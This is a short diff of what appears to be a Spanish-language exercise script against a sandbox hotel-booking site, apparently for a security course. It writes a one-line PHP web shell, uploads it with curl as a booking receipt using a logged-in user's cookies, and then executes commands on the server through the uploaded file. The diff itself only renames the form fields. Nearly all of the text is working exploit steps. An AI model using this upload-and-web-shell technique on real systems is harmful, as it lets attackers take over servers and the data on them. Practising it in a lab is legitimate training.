@@ -145,7 +145,7 @@ printf '<?php system($_GET["c"]); ?>' > shell.php
 
 # 2) subirla como comprobante en una reserva (ajustar nombres de campo si difieren)
 curl -sk -b cookies_user1.txt -X POST https://room404.iti922.tusandbox.com/reservar.php \
-  -F "habitacion=1" -F "entrada=2026-12-20" -F "salida=2026-12-22" -F "comprobante=@shell.php;type=application/x-php"
+  -F "habitacion_id=1" -F "fecha_entrada=2026-12-20" -F "fecha_salida=2026-12-22" -F "comprobante=@shell.php;type=application/x-php"
 
 # 3) ejecutar comandos en el servidor
 curl -sk "https://room404.iti922.tusandbox.com/uploads/shell.php?c=id"
